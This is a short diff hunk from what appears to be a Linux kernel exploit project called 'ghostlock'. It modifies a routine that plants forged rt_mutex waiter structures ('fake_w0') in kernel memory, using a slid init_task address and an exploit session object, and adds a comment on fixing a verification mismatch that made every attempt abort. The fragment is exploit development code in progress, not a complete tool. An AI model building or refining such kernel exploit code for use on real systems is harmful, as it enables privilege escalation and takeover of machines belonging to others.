@@ -429,11 +429,22 @@ namespace ghostlock::route {
             const auto plant_spec_for =
                     [sbase, plant_delta](std::uintptr_t lock_va,
                                          std::uintptr_t node_va) {
+                /* pass6.7 (DIAGNOSIS12 §6): the legacy page-base lock's
+                 * header points at the W0 waiter (the planter writes
+                 * legacy_header{fake_w0}); the verifier must expect the SAME
+                 * node or it compares 0 against fake_w0 and aborts every
+                 * attempt at the byte the two disagree on (the pass6.6
+                 * PLANT_RECYCLED field=lock_header off=3721 class). */
+                const std::uintptr_t header_node =
+                        node_va != 0
+                                ? node_va
+                                : session::g_exploit_session.heap.current
+                                          .fake_w0;
                 return memory::RtMutexPlantSpec{
-                        sbase, lock_va, node_va, node_va,
+                        sbase, lock_va, node_va, header_node,
                         static_cast<uintptr_t>(
                                 ghostlock::profile::slide_init_task()),
-                        static_cast<uint32_t>(kernel::FAKE_WAITER_PRIO),
+                        memory::kRtMutexSentinelPrio,
                         plant_delta};
             };
             const auto check_plant = [pbuf](const memory::RtMutexPlantSpec &spec) {
